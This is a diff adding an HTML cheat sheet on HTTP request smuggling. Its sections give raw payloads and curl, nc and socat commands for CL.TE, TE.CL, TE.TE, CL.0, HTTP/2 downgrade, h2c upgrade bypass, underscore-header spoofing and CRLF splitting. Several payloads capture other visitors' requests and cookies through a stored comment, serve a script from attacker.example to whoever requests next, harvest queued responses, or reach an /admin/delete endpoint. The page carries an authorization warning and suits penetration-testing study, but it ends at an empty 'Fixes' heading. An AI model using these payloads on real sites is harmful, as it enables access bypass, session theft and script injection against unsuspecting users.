@@ -1,0 +1,367 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>HTTP request smuggling — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Web<span>Smuggling</span></div>
+  <span class="tag">HTTP request smuggling reference · desync, splitting and tunnels</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>HTTP request smuggling — Reference</h1>
+    <div class="sub">A proxy and the server behind it share one connection and disagree about where a request ends. What one of them leaves unread is the beginning of the next request for the other</div>
+  </div>
+  <div id="content">
+<p>A practical reference for testing sites that sit behind a reverse proxy, a load balancer or a CDN. Use only on systems you are authorized to test: what is left on a shared connection lands on whoever asks next.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Is there a front end? The same broken request answered by two different error pages. Server, Via, the look of a 400 and of a 404.</span><span class="ln">2. Timing first, CL.TE before TE.CL. A request that hangs for seconds, or a 504, is somebody waiting for the rest.</span><span class="ln">3. Nothing: obfuscate Transfer-Encoding (TE.TE), POST to a file or an error page (CL.0), ask for h2c, try HTTP/2 with a false length, a line break in the path.</span><span class="ln">4. Confirm with a difference: smuggle a G, or a GET for a page that does not exist, and watch it land on the next ordinary request.</span><span class="ln">5. Decide what goes inside: a path the front end forbids, a header only it may set, a request that stores what follows, a header that is printed back.</span><span class="ln">6. Count the bytes. A line break is two. A chunk's size is hexadecimal. The tool must not correct Content-Length.</span><span class="ln">7. Try it on yourself before a victim. Wrong by one byte looks like a 400, a 405 or a hang on the next request.</span><span class="ln">8. On a live site, probe by timing and stop there until somebody says go: everything else is somebody's request.</span></code></pre>
+<h1 id="basics">Two readers, one line</h1>
+<p>A front end keeps a few connections open to the back end and sends everybody's requests down them, one after another. Nothing on the wire separates two requests except each reader's own idea of where the first one ends: <code>Content-Length</code> bytes, or the empty chunk when it says <code>Transfer-Encoding: chunked</code>. With both headers present the standard says chunks win. Not every program agrees.</p>
+<table>
+<thead><tr><th>Kind</th><th>The front end goes by</th><th>The back end goes by</th><th>Where the smuggled part travels</th></tr></thead>
+<tbody>
+<tr><td>CL.TE</td><td><code>Content-Length</code></td><td>chunks</td><td>After the empty chunk, <code>0</code></td></tr>
+<tr><td>TE.CL</td><td>chunks</td><td><code>Content-Length</code></td><td>Inside the first chunk</td></tr>
+<tr><td>TE.TE</td><td>both read chunks</td><td>one is made to ignore the header</td><td>As CL.TE or TE.CL</td></tr>
+<tr><td>CL.0</td><td><code>Content-Length</code></td><td>nothing: it never reads the body</td><td>The whole body</td></tr>
+<tr><td>H2.CL, H2.TE</td><td>HTTP/2 frames, then rewrites to HTTP/1.1</td><td>a length or a coding the client wrote</td><td>The HTTP/2 body</td></tr>
+<tr><td>h2c</td><td>one request that asks to switch protocol</td><td>HTTP/2, directly</td><td>Everything sent after the switch</td></tr>
+<tr><td>Splitting</td><td>one address with a line break in it</td><td>two requests</td><td>Inside the address</td></tr>
+</tbody>
+</table>
+<p>Three rules: HTTP/1.1 written by hand, no tool correcting the lengths, and every line break is <code>\r\n</code>, two bytes.</p>
+<pre><code><span class="ln">( printf 'GET / HTTP/1.1\r\nHost: target.example\r\n\r\n'; sleep 3 ) | nc target.example 80</span><span class="ln">( printf 'GET / HTTP/1.1\r\nHost: target.example\r\n\r\n'; sleep 3 ) | openssl s_client -quiet -connect target.example:443 -servername target.example</span><span class="ln"><span class="c-cmt"># Burp Repeater: switch off "Update Content-Length", and the protocol to HTTP/1 in the Inspector</span></span><span class="ln"><span class="c-cmt"># Burp extensions: HTTP Request Smuggler (Launch smuggle probe), Turbo Intruder</span></span></code></pre>
+<h1 id="detect">Is it there? Timing</h1>
+<p>Timing is the only probe that leaves nothing behind when it is done in this order.</p>
+<pre><code><span class="ln">POST / HTTP/1.1</span><span class="ln">Host: target.example</span><span class="ln">Content-Length: 4</span><span class="ln">Transfer-Encoding: chunked</span><span class="ln blank">&nbsp;</span><span class="ln">1</span><span class="ln">A</span><span class="ln">X</span></code></pre>
+<table>
+<thead><tr><th>What happens</th><th>What it means</th></tr></thead>
+<tbody>
+<tr><td>It hangs, then a 504 or a closed connection</td><td>CL.TE. The front end passed four bytes, the back end reads chunks and waits for the rest of one</td></tr>
+<tr><td>A 400 at once</td><td>The front end reads chunks and saw <code>X</code> where a size belongs. Try the second probe</td></tr>
+<tr><td>An ordinary answer</td><td>The front end reads chunks and dropped what did not fit, or both go by <code>Content-Length</code></td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">POST / HTTP/1.1</span><span class="ln">Host: target.example</span><span class="ln">Content-Length: 6</span><span class="ln">Transfer-Encoding: chunked</span><span class="ln blank">&nbsp;</span><span class="ln">0</span><span class="ln blank">&nbsp;</span><span class="ln">X</span></code></pre>
+<table>
+<thead><tr><th>What happens</th><th>What it means</th></tr></thead>
+<tbody>
+<tr><td>It hangs, then a 504</td><td>TE.CL. The front end passed the empty chunk, the back end waits for a sixth byte</td></tr>
+<tr><td>An ordinary answer</td><td>Both read chunks (try TE.TE), or the site is CL.TE and the <code>X</code> is now on the line</td></tr>
+</tbody>
+</table>
+<p>That last line is why the order matters: on a CL.TE site the second probe poisons the next request. Then confirm with a difference, on a quiet path:</p>
+<pre><code><span class="ln">0</span><span class="ln blank">&nbsp;</span><span class="ln">G                                   &lt;- CL.TE: the next request is for "GPOST" or "GGET"</span><span class="ln blank">&nbsp;</span><span class="ln">0</span><span class="ln blank">&nbsp;</span><span class="ln">GET /nothing-here HTTP/1.1          &lt;- or: the next ordinary request is answered 404</span><span class="ln">X-Ignore: X</span></code></pre>
+<table>
+<thead><tr><th>The request that follows is answered</th><th>Meaning</th></tr></thead>
+<tbody>
+<tr><td>404 for a page nobody asked for, <code>Unrecognized method GPOST</code>, 405, 501</td><td>It works</td></tr>
+<tr><td>Somebody else's page</td><td>It works and there is live traffic: stop</td></tr>
+<tr><td>400</td><td>It arrives but is badly written: two <code>Host</code> headers, a length that is short</td></tr>
+<tr><td>As always</td><td>Not this kind, or each request travels on a connection of its own. Repeat ten times</td></tr>
+</tbody>
+</table>
+<h1 id="clte">CL.TE</h1>
+<pre><code><span class="ln">POST / HTTP/1.1</span><span class="ln">Host: target.example</span><span class="ln">Content-Length: 37                  &lt;- everything below the blank line, to the last byte</span><span class="ln">Transfer-Encoding: chunked</span><span class="ln blank">&nbsp;</span><span class="ln">0</span><span class="ln blank">&nbsp;</span><span class="ln">GET /admin HTTP/1.1</span><span class="ln">X-Ignore: X</span></code></pre>
+<p>The back end stops at <code>0</code>. The rest waits on the line, and the request line of whoever comes next is glued to <code>X-Ignore: X</code> as part of its value. Their headers, cookie included, become headers of my request. To keep them out, end with a body instead:</p>
+<pre><code><span class="ln">GET /admin HTTP/1.1</span><span class="ln">Host: localhost</span><span class="ln">Content-Type: application/x-www-form-urlencoded</span><span class="ln">Content-Length: 10</span><span class="ln blank">&nbsp;</span><span class="ln">x=</span></code></pre>
+<h1 id="tecl">TE.CL</h1>
+<pre><code><span class="ln">POST / HTTP/1.1</span><span class="ln">Host: target.example</span><span class="ln">Content-Length: 4                   &lt;- only the line with the size: "40" and its line break</span><span class="ln">Transfer-Encoding: chunked</span><span class="ln blank">&nbsp;</span><span class="ln">40                                  &lt;- the chunk's length, in hexadecimal</span><span class="ln">POST /admin HTTP/1.1</span><span class="ln">Host: localhost</span><span class="ln">Content-Length: 15                  &lt;- longer than what follows, so the back end waits for more</span><span class="ln blank">&nbsp;</span><span class="ln">x=1</span><span class="ln">0</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>The back end reads four bytes and takes the chunk for the next request. If that request were complete it would be answered at once, with nobody there to receive the answer. A <code>Content-Length</code> a few bytes longer than what is left (<code>x=1</code>, a line break, <code>0</code>, two line breaks: ten bytes) makes it wait and take the missing five from the next request. The last blank line after <code>0</code> must be there.</p>
+<h1 id="tete">TE.TE: a header only one of them understands</h1>
+<p>Both read chunks. Find a spelling one of them does not recognise, add it to each timing probe and see which probe starts to hang.</p>
+<pre><code><span class="ln">Transfer-Encoding: xchunked</span><span class="ln">Transfer-Encoding: chunked, identity</span><span class="ln">Transfer-Encoding : chunked</span><span class="ln">Transfer-Encoding:[tab]chunked</span><span class="ln">[space]Transfer-Encoding: chunked</span><span class="ln">Transfer-Encoding:[\x0b]chunked</span><span class="ln">X: X[\n]Transfer-Encoding: chunked</span><span class="ln">Transfer-Encoding</span><span class="ln"> : chunked</span><span class="ln">Transfer-Encoding: chunked            the header twice, in either order:</span><span class="ln">Transfer-encoding: cow                one believes the first, the other the last</span></code></pre>
+<h1 id="cl0">CL.0: a body nobody reads</h1>
+<p>A file, a redirect or an error page is answered without a look at the body. If the front end reuses the connection, the body is the next request. No <code>Transfer-Encoding</code> anywhere.</p>
+<pre><code><span class="ln">POST /static/logo.svg HTTP/1.1</span><span class="ln">Host: target.example</span><span class="ln">Content-Length: 32</span><span class="ln blank">&nbsp;</span><span class="ln">GET /admin HTTP/1.1</span><span class="ln">X-Ignore: X</span></code></pre>
+<p>Where to look: every file the front page loads, a path that does not exist, a redirect (<code>/static</code> without the slash), <code>/robots.txt</code>, <code>/favicon.ico</code>. Two requests on one connection (Repeater: a group, "Send group in sequence, single connection"), or one after the other through a front end that keeps its connection.</p>
+<table>
+<thead><tr><th>Behind the proxy</th><th>Falls?</th></tr></thead>
+<tbody>
+<tr><td>Python's <code>http.server</code> with <code>protocol_version = "HTTP/1.1"</code>, Werkzeug 2.1.0 (<code>app.run</code>)</td><td>Yes</td></tr>
+<tr><td>nginx in front without <code>keepalive</code> in the <code>upstream</code></td><td>No: one connection per request</td></tr>
+<tr><td>No proxy at all, and the victim's own browser reuses the connection</td><td>Client-side desync: a page of mine sends the POST with <code>fetch</code></td></tr>
+</tbody>
+</table>
+<h1 id="h2">HTTP/2 in front, HTTP/1.1 behind</h1>
+<p>HTTP/2 frames carry their own length, so a <code>content-length</code> or a <code>transfer-encoding</code> header written by the client is only text. A front end that rewrites the request as HTTP/1.1 and passes that text on has handed the back end a lie.</p>
+<pre><code><span class="ln">H2.CL   POST / HTTP/2   content-length: 0             body: GET /admin HTTP/1.1\r\nHost: x\r\nContent-Length: 5\r\n\r\nx=1</span><span class="ln">H2.TE   POST / HTTP/2   transfer-encoding: chunked    body: 0\r\n\r\nGET /404 HTTP/1.1\r\nX-Ignore: X</span><span class="ln">CRLF    a header "foo" with the value   bar\r\nTransfer-Encoding: chunked     (Burp Inspector: Shift+Enter)</span><span class="ln">CRLF    in a header's name, in :path, in :method: the same idea where the front end checks less</span></code></pre>
+<pre><code><span class="ln">printf 'GET /admin HTTP/1.1\r\nHost: localhost\r\nX: y' &gt; c.txt</span><span class="ln">curl -sk --http2 -H 'Content-Length: 0' --data-binary @c.txt https://target.example/ -o /dev/null --next -sk --http2 https://target.example/</span></code></pre>
+<p>Most current proxies count again or answer 400. This lab has no HTTP/2 front end.</p>
+<h1 id="h2c">h2c: an upgrade the proxy waves through</h1>
+<pre><code><span class="ln">GET / HTTP/1.1</span><span class="ln">Host: target.example</span><span class="ln">Upgrade: h2c</span><span class="ln">HTTP2-Settings: AAMAAABkAAQAoAAAAAIAAAAA</span><span class="ln">Connection: Upgrade, HTTP2-Settings</span></code></pre>
+<p>If the proxy passes those headers on and the server answers <code>101 Switching Protocols</code>, the proxy stops reading and only joins the two ends. What follows is HTTP/2 between me and the back end: no path rules, no authentication, no WAF.</p>
+<pre><code><span class="ln">curl -s --http2 http://target.example/ http://target.example/admin -w '\n[HTTP/%{http_version} %{http_code}]\n'</span><span class="ln"><span class="c-cmt"># over TLS curl will not ask for it. Strip the TLS locally:</span></span><span class="ln">socat TCP-LISTEN:8081,bind=127.0.0.1,fork,reuseaddr OPENSSL:target.example:443,verify=0 &amp;</span><span class="ln">curl -s --http2 -H 'Host: target.example' http://127.0.0.1:8081/ http://127.0.0.1:8081/admin</span><span class="ln"><span class="c-cmt"># or: python3 h2csmuggler.py -x https://target.example/ https://target.example/admin</span></span></code></pre>
+<table>
+<thead><tr><th>Proxy</th><th>Passes the upgrade</th></tr></thead>
+<tbody>
+<tr><td>nginx</td><td>Only with the WebSocket recipe: <code>proxy_set_header Upgrade $http_upgrade</code> and <code>Connection $http_connection</code> (or <code>"upgrade"</code>)</td></tr>
+<tr><td>HAProxy before 2.4</td><td>As installed</td></tr>
+<tr><td>Caddy</td><td>As installed, when the server behind is hypercorn</td></tr>
+<tr><td>Varnish</td><td>With <code>return (pipe)</code> for <code>Upgrade</code></td></tr>
+<tr><td>Apache</td><td>With <code>ProxyPass … upgrade=ANY</code></td></tr>
+</tbody>
+</table>
+<table>
+<thead><tr><th>Server behind</th><th>Accepts h2c</th></tr></thead>
+<tbody>
+<tr><td>hypercorn (Quart, FastAPI), lighttpd</td><td>As installed</td></tr>
+<tr><td>Apache</td><td>With <code>Protocols h2c http/1.1</code></td></tr>
+<tr><td>Tomcat, Spring Boot</td><td>With HTTP/2 enabled</td></tr>
+<tr><td>Go</td><td>When the code uses <code>h2c.NewHandler</code></td></tr>
+<tr><td>gunicorn, uvicorn, waitress, Node, PHP, puma</td><td>No</td></tr>
+</tbody>
+</table>
+<p>A WebSocket does the same to a proxy that believes a <code>101</code> it never saw: <code>Upgrade: websocket</code> with a wrong <code>Sec-WebSocket-Version</code> behind Varnish, or a status code I control through an SSRF behind nginx.</p>
+<h1 id="state">Only the first request is checked</h1>
+<p>Some front ends decide once per connection: they validate the first request (its path, its <code>Host</code>) and send everything after it to the same place. Two requests on one connection, the first one allowed:</p>
+<pre><code><span class="ln">GET /public HTTP/1.1</span><span class="ln">Host: target.example</span><span class="ln blank">&nbsp;</span><span class="ln">GET /admin HTTP/1.1</span><span class="ln">Host: localhost</span><span class="ln blank">&nbsp;</span></code></pre>
+<pre><code><span class="ln">curl -s https://target.example/public https://target.example/admin      # curl reuses the connection for the second address</span><span class="ln"><span class="c-cmt"># the server answers "Connection: close" and curl hangs up: both requests in one send, without waiting for the first answer</span></span><span class="ln">( printf 'GET /public HTTP/1.1\r\nHost: target.example\r\n\r\nGET /admin HTTP/1.1\r\nHost: localhost\r\n\r\n'; sleep 3 ) | nc target.example 80</span></code></pre>
+<table>
+<thead><tr><th>In the proxy's code</th><th>Try</th></tr></thead>
+<tbody>
+<tr><td>One <code>recv</code>, a look at the first request, the whole buffer forwarded</td><td>The two requests above in a single send</td></tr>
+<tr><td>It forces POST or inspects the body</td><td><code>Content-Length: 1</code>, one letter, and the second request glued after it</td></tr>
+<tr><td><code>path.startswith("/admin")</code></td><td><code>//admin</code>, <code>/./admin</code>, <code>/%61dmin</code></td></tr>
+<tr><td>It reads <code>Content-Length</code> and never mentions chunks</td><td>CL.TE</td></tr>
+</tbody>
+</table>
+<h1 id="underscores">Names with underscores</h1>
+<p>CGI, and WSGI after it, hand a program its headers as variables: <code>X-Remote-User</code> becomes <code>HTTP_X_REMOTE_USER</code>. So does <code>X_Remote_User</code>. A proxy that deletes or overwrites the first has never heard of the second.</p>
+<pre><code><span class="ln">curl -s https://target.example/admin -H 'X_Real_IP: 127.0.0.1' -H 'X_Forwarded_For: 127.0.0.1' -H 'X_Forwarded_User: admin' -H 'X_Remote_User: admin' -H 'X_Forwarded_Host: localhost'</span></code></pre>
+<table>
+<thead><tr><th>What the proxy does with the real header</th><th>Does mine count?</th></tr></thead>
+<tbody>
+<tr><td>Deletes it and sets nothing</td><td>Yes, behind <code>wsgiref</code>, old gunicorn (20.0), cheroot (CherryPy), puma, <code>php -S</code></td></tr>
+<tr><td>Adds its own after mine</td><td>Where the server joins them as <code>mine,theirs</code> and the application takes the first</td></tr>
+<tr><td>The proxy is nginx</td><td>No: it drops names with underscores unless <code>underscores_in_headers on</code></td></tr>
+<tr><td>Behind: current gunicorn, waitress, Werkzeug 3, PHP-FPM</td><td>No</td></tr>
+</tbody>
+</table>
+<p>A relative: a header named in <code>Connection</code> is deleted by a proxy that follows the standard. <code>Connection: close, X-Real-IP</code> can remove the header the back end trusts, and what it falls back to is the address of the proxy.</p>
+<h1 id="inside">What to put inside</h1>
+<table>
+<thead><tr><th>What I see</th><th>What I smuggle</th></tr></thead>
+<tbody>
+<tr><td><code>/admin</code> is refused by the front end</td><td>A request for it</td></tr>
+<tr><td>The panel wants <code>localhost</code>, or a header I do not know</td><td><code>Host: localhost</code>. Then read what the front end adds</td></tr>
+<tr><td>A comment, a profile, a search that keeps or prints what I send, and other users</td><td>A request that stores or prints what follows it</td></tr>
+<tr><td><code>User-Agent</code> or another header printed in a page</td><td>That page, with a script in the header</td></tr>
+<tr><td>Users sign in all the time</td><td>A complete request: the queue of answers</td></tr>
+<tr><td><code>/static</code> redirects using my <code>Host</code></td><td>The page's script, redirected to my server</td></tr>
+<tr><td><code>X-Cache</code>, <code>Age</code></td><td>The answer to my request, kept by the cache under their address</td></tr>
+</tbody>
+</table>
+<h1 id="rewriting">Reading what the front end adds</h1>
+<p>The front end adds headers I never see: the client's address, a user, an internal token. A page that prints what it is sent shows them, if the request it prints is the next customer's.</p>
+<pre><code><span class="ln">0</span><span class="ln blank">&nbsp;</span><span class="ln">POST /search HTTP/1.1</span><span class="ln">Content-Type: application/x-www-form-urlencoded</span><span class="ln">Content-Length: 400                 &lt;- much longer than "q="</span><span class="ln blank">&nbsp;</span><span class="ln">q=</span></code></pre>
+<p>Then an ordinary request of mine, long enough to fill the 400 bytes: give it a body of padding. The search page comes back with that request inside, as the back end received it. Too short a length cuts the list of headers. Too long and the back end waits for bytes that never come.</p>
+<p>Then smuggle again with my own copy of the header. It goes before the header that swallows the next request line: most programs believe the first copy.</p>
+<pre><code><span class="ln">0</span><span class="ln blank">&nbsp;</span><span class="ln">GET /admin HTTP/1.1</span><span class="ln">X-Internal-Role: admin</span><span class="ln">X-Ignore: X</span></code></pre>
+<h1 id="capture">Capturing somebody else's request</h1>
+<p>The same idea with a field that is stored: a comment, a display name, a note.</p>
+<pre><code><span class="ln">0</span><span class="ln blank">&nbsp;</span><span class="ln">POST /post/comment HTTP/1.1</span><span class="ln">Cookie: session=MINE</span><span class="ln">Content-Type: application/x-www-form-urlencoded</span><span class="ln">Content-Length: 900</span><span class="ln blank">&nbsp;</span><span class="ln">csrf=MINE&amp;postId=1&amp;name=a&amp;comment=</span></code></pre>
+<p>The field that keeps the text goes last. The next request on the line, whoever makes it, becomes the comment: request line, headers and cookies, <code>HttpOnly</code> ones included.</p>
+<table>
+<thead><tr><th>What I get</th><th>Fix</th></tr></thead>
+<tbody>
+<tr><td>The request stops before <code>Cookie:</code></td><td>A longer <code>Content-Length</code></td></tr>
+<tr><td>Nothing is stored, the victim gets an error</td><td>Shorter: the back end waited for more than the request had</td></tr>
+<tr><td>It stops at an <code>&amp;</code></td><td>A form field ends there. That is all this field can hold</td></tr>
+<tr><td>My own request is what was captured</td><td>I asked for something before the victim did</td></tr>
+</tbody>
+</table>
+<h1 id="deliver">Delivering a header to a victim</h1>
+<p>A page prints <code>User-Agent</code>, <code>Referer</code> or <code>X-Forwarded-For</code> without escaping. Nobody can make a victim's browser send those, so alone it is worth nothing. Smuggled, the request is mine and the answer is theirs:</p>
+<pre><code><span class="ln">0</span><span class="ln blank">&nbsp;</span><span class="ln">GET /page HTTP/1.1</span><span class="ln">User-Agent: "&gt;&lt;script src=//attacker.example/x.js&gt;&lt;/script&gt;</span><span class="ln">Content-Type: application/x-www-form-urlencoded</span><span class="ln">Content-Length: 5</span><span class="ln blank">&nbsp;</span><span class="ln">x=1</span></code></pre>
+<p>No click and no link: whoever asks for anything next is handed that page. The same works for a redirect built from <code>Host</code> (<code>GET /static HTTP/1.1</code> with <code>Host: attacker.example</code>): smuggle it in front of a victim's request for a script and their page loads mine.</p>
+<h1 id="queue">The queue of answers</h1>
+<p>A smuggled request that is complete gets an answer of its own. The front end now has one answer more than it has questions and hands each customer the answer meant for the one before. Keep asking and collect: pages of other users, <code>Set-Cookie</code> from somebody's sign-in.</p>
+<pre><code><span class="ln">0</span><span class="ln blank">&nbsp;</span><span class="ln">GET /anything HTTP/1.1</span><span class="ln">Host: target.example</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>It needs a front end that does not notice an answer nobody asked for. The counter of this lab hangs up on a line that has one, so it does not work here.</p>
+<h1 id="splitting">A line break in the address</h1>
+<p>nginx keeps the decoded path in <code>$uri</code>. Written into the request it sends on, as in <code>proxy_pass http://app$uri;</code>, a <code>%0d%0a</code> of mine arrives as a real line break, in a current nginx and whatever stands behind it.</p>
+<pre><code><span class="ln">curl -s -o /dev/null -w '%{http_code}\n' 'https://target.example/%20HTTP/1.1%0d%0aX:%20y'      # the front page instead of a 404: yes</span><span class="ln">curl -s -D- -o /dev/null 'https://target.example/zqx%0d%0aX-Zqx:%20yes' | grep -i x-zqx          # in the answer: it is a redirect, "return 302 …$uri"</span></code></pre>
+<p>What the back end receives, decoded. The first request is the one nginx thinks it sent, and what nginx wrote after my address becomes a third:</p>
+<pre><code><span class="ln">GET /zqx HTTP/1.1</span><span class="ln">Host: localhost</span><span class="ln blank">&nbsp;</span><span class="ln">POST /admin/delete HTTP/1.1</span><span class="ln">Host: localhost</span><span class="ln">X-Real-IP: 127.0.0.1</span><span class="ln">Content-Type: application/x-www-form-urlencoded</span><span class="ln">Content-Length: 15</span><span class="ln blank">&nbsp;</span><span class="ln">username=carlosGET /zqx HTTP/1.0</span><span class="ln">Host: app</span><span class="ln">X-Real-IP: 203.0.113.9</span></code></pre>
+<p>In the address every blank is <code>%20</code> and every line break <code>%0d%0a</code>. Only the first answer comes back, so check the effect some other way. To change only the headers of an allowed request, stop after the first blank line: mine come first.</p>
+<table>
+<thead><tr><th>Where else</th><th></th></tr></thead>
+<tbody>
+<tr><td>Apache 2.4.0 to 2.4.55 (CVE-2023-25690)</td><td><code>RewriteRule "^/x/(.*)" "http://app/?id=$1" [P]</code>: the same, through the captured group</td></tr>
+<tr><td>An SSRF through an old HTTP client (Node 8, old <code>urllib</code>)</td><td>A line break in the URL the application fetches for me</td></tr>
+<tr><td><code>$document_uri</code>, <code>$uri</code> in <code>rewrite</code>, <code>return</code>, <code>proxy_set_header</code></td><td>Same variable, same problem. <code>$request_uri</code> is not decoded</td></tr>
+</tbody>
+</table>
+<h1 id="config">With the configuration or the code in hand</h1>
+<table>
+<thead><tr><th>I read</th><th>I try</th></tr></thead>
+<tbody>
+<tr><td><code>proxy_set_header Upgrade $http_upgrade;</code> in front of hypercorn, Go, Tomcat</td><td>h2c</td></tr>
+<tr><td><code>proxy_pass http://app$uri</code>, <code>rewrite ^ $uri</code></td><td>A line break in the path</td></tr>
+<tr><td><code>keepalive 8;</code> in an <code>upstream</code>, and a back end that serves files or errors itself</td><td>CL.0</td></tr>
+<tr><td><code>proxy_set_header X-Real-IP $remote_addr;</code> and a WSGI or CGI program behind</td><td>The same name with underscores</td></tr>
+<tr><td><code>http-reuse always</code> (HAProxy), any pool of upstream connections</td><td>Everything here needs it. Without reuse there is no next request</td></tr>
+<tr><td>A proxy written in the application's own language</td><td>Two requests in one send, CL.TE, the path spelled another way</td></tr>
+<tr><td>A product and a version</td><td>Its advisories for "request smuggling": HAProxy before 2.0.6 (<code>\x0b</code> before <code>chunked</code>), HAProxy 2.0 to 2.5 (CVE-2021-40346), gunicorn before 22 (CVE-2024-1135), Go before 1.13.1 (a blank before the colon)</td></tr>
+</tbody>
+</table>
+<h1 id="fixes">Fixes</h1>
